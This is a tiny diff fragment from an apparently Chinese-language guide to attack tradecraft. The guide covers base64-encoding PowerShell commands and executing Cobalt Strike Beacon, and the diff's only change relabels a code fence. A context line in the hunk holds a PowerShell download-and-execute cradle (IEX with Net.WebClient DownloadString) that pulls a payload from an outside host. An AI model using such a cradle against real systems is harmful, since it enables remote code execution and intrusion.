@@ -47,7 +47,7 @@ $encodedCommand = [Convert]::ToBase64String($bytes)
 ```bash
 # Linux中编码
 echo -n 'IEX (New-Object Net.WebClient).DownloadString("http://nickelviper.com/a")' | iconv -t UTF-16LE | base64 -w 0
-```
+```text
 
 **Cobalt Strike Beacon执行**:
 ```
